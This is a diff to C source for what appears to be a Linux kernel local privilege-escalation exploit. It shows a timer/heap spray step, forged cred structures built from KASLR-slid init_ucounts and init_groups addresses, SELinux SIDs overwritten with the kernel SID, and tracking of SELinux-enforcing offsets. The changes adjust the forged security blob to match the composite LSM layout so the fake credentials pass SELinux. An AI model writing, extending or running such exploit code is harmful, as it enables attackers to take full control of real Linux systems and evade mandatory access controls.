@@ -170,6 +170,7 @@ static struct cred_layout g_cred = {
     .ucounts_offset = 0x98,
     .group_info_offset = 0xa0,
     .sid_offset = 4,
+    .security_blob = 0,
 };
 static unsigned g_timer_node_off = 0x78;
 /* mm_page_alloc record: gfp_flags at 0x18 as an unsigned long on 6.x; the
@@ -1093,12 +1094,22 @@ static int parse_kb(const char *s, unsigned long *out)
 
 static void trace_buffer_prepare(void)
 {
-    static const char want[] = "2048";
+    /* Diagnostic tuning (like TIMER_SPRAY_*): the bare guest boots with a
+     * tiny ring and some host harnesses want a larger one than the product
+     * default; the product path keeps 2048. */
+    char want[32] = "2048";
     char buf[64], shown[64];
     unsigned long kb = 0;
     ssize_t r = -1;
     int fd, rc, parsed = 0;
     size_t k;
+    {
+        const char *e = getenv("TIMER_TRACE_KB");
+        int v = e ? atoi(e) : 0;
+
+        if (v >= 1024 && v <= 1048576)
+            snprintf(want, sizeof want, "%d", v);
+    }
 
     rc = wr(TR "/buffer_size_kb", want);
     fd = open(TR "/buffer_size_kb", O_RDONLY);
@@ -4914,7 +4925,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
             size_t blob = 0, cand[] = {0x1f00, 0x1000, 0x1800, 0x800,
                                        0x100, 0x0};
             size_t cred_end = 0x10; /* usage + uid/gid */
+            /* The fake security blob must cover the SELinux struct at its
+             * runtime LSM offset (security_blob) and its sid field. */
+            size_t blob_need = (size_t)g_cred.security_blob +
+                               g_cred.sid_offset + 4;
             int fit = 0;
+
+            if (blob_need < 8)
+                blob_need = 8;
 
 #define CRED_END(offset, size)                                                \
     do                                                                        \
@@ -4949,9 +4967,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
             {
                 size_t b = cand[i];
 
-                if (b + 0x40 > 0x2000)
+                if (b + blob_need > 0x2000)
                     continue;
-                if (b + 0x40 <= off || off + cred_end <= b)
+                if (b + blob_need <= off || off + cred_end <= b)
                 {
                     blob = b;
                     fit = 1;
@@ -4992,9 +5010,15 @@ static void run_plant(unsigned long long target, int tag, int mode,
                     INIT_UCOUNTS_STATIC + g_slide;
             *(unsigned long long *)(payload + off + g_cred.group_info_offset) =
                 INIT_GROUPS_STATIC + g_slide;
-            *(unsigned int *)(payload + blob) = SELINUX_SID_KERNEL; /* osid */
-            *(unsigned int *)(payload + blob + g_cred.sid_offset) =
-                SELINUX_SID_KERNEL;
+            /* The composite LSM cred blob is assigned in CONFIG_LSM order:
+             * cred->security + security_blob is the SELinux cred blob. Bytes
+             * before it belong to another LSM (Landlock's domain pointer at
+             * offset 0) and stay zero: a NULL domain is a valid task with no
+             * Landlock ruleset. */
+            *(unsigned int *)(payload + blob + g_cred.security_blob) =
+                SELINUX_SID_KERNEL; /* osid */
+            *(unsigned int *)(payload + blob + g_cred.security_blob +
+                              g_cred.sid_offset) = SELINUX_SID_KERNEL;
             logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
                  tag, off, blob, page + blob);
         }
@@ -6289,6 +6313,10 @@ int main(int argc, char **argv)
              g_page_gfp_size, g_timer_node_off);
         logf("[+] profile %s (fake constants %s)\n", profile_path,
              profile.has_fake ? "present" : "absent");
+        if (profile.has_cred)
+            logf("[+] cred layout: security@%u sid@%u blob@%u\n",
+                 g_cred.security_offset, g_cred.sid_offset,
+                 g_cred.security_blob);
         g_selinux_enforcing_off = profile.selinux_enforcing_off;
         g_selinux_initialized_off = profile.selinux_initialized_off;
         g_sig_enforce = profile.sig_enforce;
